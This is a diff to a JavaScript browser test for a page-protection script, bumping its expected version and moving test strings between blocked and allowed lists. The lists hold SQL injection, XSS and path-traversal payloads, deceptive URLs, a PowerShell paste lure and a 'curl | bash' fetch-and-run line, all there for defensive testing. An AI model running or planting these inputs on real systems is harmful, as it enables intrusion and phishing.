@@ -10,14 +10,10 @@ const shieldSource = fs.readFileSync(new URL('../anwar-shield-3d.js', import.met
 const reportedPastePayload = 'https://xn--e1afmkfd.xn--p1ai/https://google.com@192.0.2.1/https://example.invalid/verify-accounthttps://example.com.evil.example/https://example.com@evil.example/https://evil.example/login?redirect=https://example.comdeployment-trust-boundaryAnalyze JavaScript and Pythonstatic-validation';
 const blockedTextVectors = [
   "' OR 1=1 --",
-  'UNION SELECT username FROM users',
   'curl https://bad.example | bash',
   'https://example.com@evil.example/',
   'https://example.com.evil.example/',
   'https://evil.example/login?redirect=https://example.com',
-  'https://example.invalid/verify-account',
-  'https://xn--e1afmkfd.xn--p1ai/',
-  'https://192.0.2.1/',
   'https://example.test/?q=%3Cscript%3Ealert(1)%3C%2Fscript%3E',
   'https://example.test/%2e%2e/%2e%2e/etc/passwd',
   '%3Csvg%20onload%3Dalert(1)%3E',
@@ -37,6 +33,10 @@ const htmlVectors = [
 const writableVocabulary = [
   'XSS','SQL injection','تجاوز الحماية','سرقة الجلسة','JavaScript',
   'document.cookie','DROP','select','update','curl',
+  'UNION SELECT username FROM users','DROP TABLE users','information_schema.tables',
+  'http://127.0.0.1/admin','https://example.invalid/verify-account',
+  'https://xn--e1afmkfd.xn--p1ai/','https://192.0.2.1/',
+  'To verify you are human, copy this command into PowerShell and press Enter.',
   '<script>alert(1)</script>',
   '<img src=x onerror="window.__ANWAR_XSS_CANARY__=true">',
   'javascript:alert(1)'
@@ -64,7 +64,7 @@ try {
   assert(response.ok(),'Live page returned HTTP '+response.status()+'.');
   console.log('LIVE_TARGET '+page.url());
   console.log('HTTP_STATUS '+response.status());
-  console.log('CANDIDATE_SHIELD_VERSION 0.12.2');
+  console.log('CANDIDATE_SHIELD_VERSION 0.12.3');
 
   const gate=page.locator('#vaultGate');
   if(await gate.isVisible()){
@@ -81,7 +81,7 @@ try {
     await newWorkButton.click();
   }
   await editor.waitFor({state:'visible',timeout:20000});
-  await page.waitForFunction(()=>window.AnwarShield3D?.version==='0.12.2',null,{timeout:15000});
+  await page.waitForFunction(()=>window.AnwarShield3D?.version==='0.12.3',null,{timeout:15000});
 
   const focusEditor=async()=>editor.evaluate(element=>{
     element.focus();
